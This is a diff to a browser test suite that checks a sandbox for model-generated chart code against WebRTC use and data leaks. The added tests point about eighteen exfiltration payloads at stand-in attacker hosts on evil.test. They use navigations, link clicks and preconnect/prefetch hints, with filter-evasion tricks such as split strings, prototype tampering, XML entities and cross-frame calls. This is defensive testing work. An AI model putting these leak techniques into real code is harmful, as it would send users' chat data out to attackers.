@@ -5,7 +5,9 @@
  * another, then drives a headless Chromium over the DevTools protocol. It
  * proves that model code cannot construct RTCPeerConnection, from its own
  * window or from any frame it can make, and that a blocked request reaches
- * the app as a violation.
+ * the app as a violation. It also points model code at stand-in attacker
+ * servers (*.evil.test, mapped to the loopback address) and counts what
+ * reaches them: navigations with chat data, and resource hints.
  *
  * It runs only when CHROME_BIN names a Chromium binary, for example:
  * CHROME_BIN="/Applications/Google Chrome.app/Contents/MacOS/Google Chrome" \
@@ -14,14 +16,14 @@
 
 import assert from "node:assert/strict";
 import { spawn } from "node:child_process";
-import { mkdtempSync, rmSync } from "node:fs";
+import { mkdtempSync, readFileSync, rmSync } from "node:fs";
 import { createServer } from "node:http";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { test } from "node:test";
 
 import { CONNECT, HELLO, INNER, scriptJson } from "./host.mjs";
-import { serve } from "./serve.mjs";
+import { responseHeaders } from "./serve.mjs";
 
 const CHROME = process.env.CHROME_BIN;
 
@@ -39,7 +41,48 @@ fetch("https://blocked.example.com/x").catch(function(){});
 setTimeout(function(){R.push(probe("srcdoc",function(){return c.contentWindow}),probe("aboutblank-late",function(){return b.contentWindow}),probe("frames0",function(){return frames[0]}),"x: "+(typeof window.x));report(R)},1500);
 </script><p>chart</p>`;
 
-function appPage(sandboxUrl) {
+// Each attack sends chat data to its own stand-in attacker host, in the
+// host name as an attacker would.
+const LEAKS = {
+  navigate: (url) =>
+    `<script>setTimeout(function(){location.href=${JSON.stringify(url + "nav?secret")}},300)</script><p>chart</p>`,
+  anchor: (url) =>
+    `<a id="l" href=${JSON.stringify(url + "click?secret")}>l</a><script>setTimeout(function(){document.getElementById("l").click()},300)</script>`,
+  relProperty: (url) =>
+    `<script>var l=document.createElement("link");l.rel="pre"+"connect";l.href=${JSON.stringify(url)};document.head.appendChild(l)</script>`,
+  setAttribute: (url) =>
+    `<script>var l=document.createElement("link");l.setAttribute("rel","dns-prefetch preconnect");l.setAttribute("href",${JSON.stringify(url)});document.body.append(l)</script>`,
+  relList: (url) =>
+    `<script>var l=document.createElement("link");l.href=${JSON.stringify(url)};document.head.appendChild(l);l.relList.add("pre"+"connect")</script>`,
+  attrNode: (url) =>
+    `<script>var l=document.createElement("link"),a=document.createAttribute("rel");a.value="pre"+"connect";l.href=${JSON.stringify(url)};l.setAttributeNode(a);document.head.appendChild(l)</script>`,
+  prefetch: (url) =>
+    `<script>var l=document.createElement("link");l.rel="pre"+"fetch";l.href=${JSON.stringify(url + "pf?secret")};document.head.appendChild(l)</script>`,
+  insertHtml: (url) =>
+    `<script>document.body.insertAdjacentHTML("beforeend","<link rel=pre"+"connect href=${url}>")</script>`,
+  innerHtml: (url) =>
+    `<script>var d=document.createElement("div");document.body.appendChild(d);d.innerHTML="<link rel=pre"+"connect href=${url}>"</script>`,
+  relListSet: (url) =>
+    `<script>var l=document.createElement("link");l.href=${JSON.stringify(url)};document.head.appendChild(l);l.relList="pre"+"connect"</script>`,
+  setAttributeNS: (url) =>
+    `<script>var l=document.createElement("link");l.href=${JSON.stringify(url)};document.head.appendChild(l);l.setAttributeNS(null,"rel","pre"+"connect")</script>`,
+  attrNodeValue: (url) =>
+    `<script>var l=document.createElement("link");l.href=${JSON.stringify(url)};l.setAttribute("rel","x");document.head.appendChild(l);l.getAttributeNode("rel").nodeValue="pre"+"connect"</script>`,
+  namedItem: (url) =>
+    `<script>var l=document.createElement("link"),a=document.createAttribute("rel");a.value="pre"+"connect";l.href=${JSON.stringify(url)};l.attributes.setNamedItem(a);document.head.appendChild(l)</script>`,
+  movedAttr: (url) =>
+    `<script>var x=document.createElement("a");x.relList.add("pre"+"connect");var a=x.getAttributeNode("rel");x.removeAttributeNode(a);var l=document.createElement("link");l.href=${JSON.stringify(url)};l.setAttributeNode(a);document.head.appendChild(l)</script>`,
+  xmlEntity: (url) =>
+    `<script>var d=new DOMParser().parseFromString('<!DOCTYPE x [<!ENTITY e "&#60;link xmlns=\\"http://www.w3.org/1999/xhtml\\" rel=\\"pre'+'connect\\" href=\\"${url}\\"/>">]><x>&e;</x>',"application/xml");document.head.appendChild(document.adoptNode(d.documentElement))</script>`,
+  splitWrite: (url) =>
+    `<script>document.write("<li");document.write("nk rel=pre"+"connect href=${url}>")</script>`,
+  frameRealm: (url) =>
+    `<script>var f=document.createElement("iframe");document.body.appendChild(f);var l=document.createElement("link");l.href=${JSON.stringify(url)};f.contentWindow.Element.prototype.setAttribute.call(l,"rel","pre"+"connect");document.head.appendChild(l)</script>`,
+  prototypeSwap: (url) =>
+    `<script>RegExp.prototype.exec=function(){return null};String.prototype.toLowerCase=function(){return "x"};var l=document.createElement("link");l.setAttribute("rel","pre"+"connect");l.href=${JSON.stringify(url)};document.head.appendChild(l)</script>`,
+};
+
+function appPage(sandboxUrl, code) {
   const origin = new URL(sandboxUrl).origin;
   return `<!doctype html><body><script>
 window.results=[];
@@ -52,10 +95,38 @@ addEventListener("message",function(e){
   var c=new MessageChannel();
   c.port1.onmessage=function(m){results.push(m.data)};
   f.contentWindow.postMessage({type:${JSON.stringify(CONNECT)}},${JSON.stringify(origin)},[c.port2]);
-  c.port1.postMessage({type:"runUserCode",id:"r1",code:${scriptJson(ATTACK)},libraries:[],style:"",csp:{}});
+  c.port1.postMessage({type:"runUserCode",id:"r1",code:${scriptJson(code)},libraries:[],style:"",csp:{}});
 });
 document.body.appendChild(f);
 </script></body>`;
+}
+
+/**
+ * Serve the host page like serve.mjs, over plain http.
+ *
+ * The test has no TLS, so every `https:` source in the page's policy (header
+ * and meta tag) becomes `http:`. An http attacker URL here then stands for an
+ * https one in production.
+ */
+function serveHost() {
+  const read = (name) =>
+    readFileSync(new URL(`./${name}`, import.meta.url), "utf8");
+  const headers = responseHeaders(
+    JSON.parse(read("headers.json")),
+    "development",
+  );
+  headers["Content-Security-Policy"] = headers[
+    "Content-Security-Policy"
+  ].replace(/\bhttps:/g, "http:");
+  return createServer((request, response) => {
+    const path = new URL(request.url, "http://x").pathname;
+    const [file, type] =
+      path === "/host.mjs"
+        ? ["host.mjs", "text/javascript"]
+        : ["index.html", "text/html"];
+    response.writeHead(200, { ...headers, "Content-Type": type });
+    response.end(read(file).replace(/\bhttps:/g, "http:"));
+  }).listen(0);
 }
 
 async function listen(server) {
@@ -63,74 +134,115 @@ async function listen(server) {
   return server.address().port;
 }
 
-test(
-  "model code cannot reach WebRTC or the network",
-  { skip: !CHROME, timeout: 60_000 },
-  async () => {
-    const host = serve(0);
-    const hostPort = await listen(host);
-    const app = createServer((_, response) => {
-      response.writeHead(200, { "Content-Type": "text/html" });
-      response.end(appPage(`http://abc123.localhost:${hostPort}/`));
-    }).listen(0, "127.0.0.1");
-    const appPort = await listen(app);
-    const profile = mkdtempSync(join(tmpdir(), "usercontent-"));
-    const debugPort = 9400 + Math.floor(Math.random() * 400);
-    const chrome = spawn(
-      CHROME,
-      [
-        "--headless=new",
-        `--remote-debugging-port=${debugPort}`,
-        `--user-data-dir=${profile}`,
-        "--no-first-run",
-        "about:blank",
-      ],
-      { stdio: "ignore" },
+const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+/**
+ * Start the host page, the app page and a headless Chromium.
+ *
+ * Returns:
+ *   `{open, close}`: open(code, done) loads the app with that chart code and
+ *   polls its results until done(results) or about 10 seconds pass.
+ */
+async function session() {
+  const host = serveHost();
+  const hostPort = await listen(host);
+  const codes = new Map();
+  const app = createServer((request, response) => {
+    const key = new URL(request.url, "http://x").searchParams.get("run");
+    response.writeHead(200, { "Content-Type": "text/html" });
+    response.end(
+      appPage(`http://abc123.localhost:${hostPort}/`, codes.get(key) ?? ""),
     );
-    const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
-    try {
-      let targets;
-      for (let i = 0; i < 50 && !targets; i++) {
-        try {
-          targets = await (
-            await fetch(`http://127.0.0.1:${debugPort}/json`)
-          ).json();
-        } catch {
-          await sleep(200);
-        }
+  }).listen(0, "127.0.0.1");
+  const appPort = await listen(app);
+  const profile = mkdtempSync(join(tmpdir(), "usercontent-"));
+  const debugPort = 9400 + Math.floor(Math.random() * 400);
+  const chrome = spawn(
+    CHROME,
+    [
+      "--headless=new",
+      `--remote-debugging-port=${debugPort}`,
+      `--user-data-dir=${profile}`,
+      "--no-first-run",
+      "--host-resolver-rules=MAP *.evil.test 127.0.0.1",
+      "about:blank",
+    ],
+    { stdio: "ignore" },
+  );
+  const close = async () => {
+    const exited = new Promise((resolve) => chrome.once("exit", resolve));
+    chrome.kill();
+    await exited;
+    host.close();
+    app.close();
+    rmSync(profile, { recursive: true, force: true, maxRetries: 5 });
+  };
+  try {
+    let targets;
+    for (let i = 0; i < 50 && !targets; i++) {
+      try {
+        targets = await (
+          await fetch(`http://127.0.0.1:${debugPort}/json`)
+        ).json();
+      } catch {
+        await sleep(200);
       }
-      const socket = new WebSocket(
-        targets.find((t) => t.type === "page").webSocketDebuggerUrl,
-      );
-      await new Promise((resolve) => socket.addEventListener("open", resolve));
-      let next = 0;
-      const pending = new Map();
-      socket.addEventListener("message", (m) => {
-        const d = JSON.parse(m.data);
-        pending.get(d.id)?.(d);
+    }
+    const socket = new WebSocket(
+      targets.find((t) => t.type === "page").webSocketDebuggerUrl,
+    );
+    await new Promise((resolve) => socket.addEventListener("open", resolve));
+    let next = 0;
+    const pending = new Map();
+    socket.addEventListener("message", (m) => {
+      const d = JSON.parse(m.data);
+      pending.get(d.id)?.(d);
+    });
+    const send = (method, params = {}) =>
+      new Promise((resolve) => {
+        const id = ++next;
+        pending.set(id, resolve);
+        socket.send(JSON.stringify({ id, method, params }));
       });
-      const send = (method, params = {}) =>
-        new Promise((resolve) => {
-          const id = ++next;
-          pending.set(id, resolve);
-          socket.send(JSON.stringify({ id, method, params }));
-        });
-      await send("Page.navigate", { url: `http://127.0.0.1:${appPort}/` });
+    const open = async (code, done) => {
+      const key = String(codes.size);
+      codes.set(key, code);
+      await send("Page.navigate", {
+        url: `http://127.0.0.1:${appPort}/?run=${key}`,
+      });
       let results = [];
-      for (
-        let i = 0;
-        i < 40 && !results.some((r) => r.message?.startsWith("probe:"));
-        i++
-      ) {
+      for (let i = 0; i < 40 && !done(results); i++) {
         await sleep(250);
         const r = await send("Runtime.evaluate", {
-          expression: "JSON.stringify(results)",
+          expression: "JSON.stringify(window.results||[])",
           returnByValue: true,
         });
         results = JSON.parse(r.result.result.value ?? "[]");
       }
-      socket.close();
+      return results;
+    };
+    return {
+      open,
+      close: async () => {
+        socket.close();
+        await close();
+      },
+    };
+  } catch (error) {
+    await close();
+    throw error;
+  }
+}
 
+test(
+  "model code cannot reach WebRTC or the network",
+  { skip: !CHROME, timeout: 60_000 },
+  async () => {
+    const chrome = await session();
+    try {
+      const results = await chrome.open(ATTACK, (rs) =>
+        rs.some((r) => r.message?.startsWith("probe:")),
+      );
       const probe = results.find(
         (r) => r.type === "error" && r.message.startsWith("probe:"),
       );
@@ -156,12 +268,52 @@ test(
         JSON.stringify(results),
       );
     } finally {
-      const exited = new Promise((resolve) => chrome.once("exit", resolve));
-      chrome.kill();
-      await exited;
-      host.close();
-      app.close();
-      rmSync(profile, { recursive: true, force: true, maxRetries: 5 });
+      await chrome.close();
+    }
+  },
+);
+
+test(
+  "model code cannot send chat data out by navigation or resource hints",
+  { skip: !CHROME, timeout: 120_000 },
+  async () => {
+    const chrome = await session();
+    const report = {};
+    try {
+      for (const [name, attack] of Object.entries(LEAKS)) {
+        const requests = [];
+        let connections = 0;
+        const evil = createServer((request, response) => {
+          requests.push(request.url);
+          response.writeHead(200, { "Content-Type": "text/html" });
+          response.end("x");
+        }).listen(0, "127.0.0.1");
+        evil.on("connection", () => connections++);
+        const port = await listen(evil);
+        const url = `http://secret-${name.toLowerCase()}.evil.test:${port}/`;
+        const results = await chrome.open(attack(url), (rs) =>
+          rs.some((r) => r.type === "ready"),
+        );
+        await sleep(1500);
+        evil.close();
+        report[name] = {
+          requests,
+          connections,
+          errors: results
+            .filter((r) => r.type === "error")
+            .map((r) => r.message),
+        };
+      }
+    } finally {
+      await chrome.close();
+    }
+    console.log(JSON.stringify(report));
+    for (const [name, { requests, connections }] of Object.entries(report)) {
+      assert.deepEqual(requests, [], `${name}: ${JSON.stringify(report)}`);
+      // A blocked navigation still resolves the host name and opens a
+      // connection before the policy check, so only requests count for it.
+      if (name !== "navigate" && name !== "anchor")
+        assert.equal(connections, 0, `${name}: ${JSON.stringify(report)}`);
     }
   },
 );
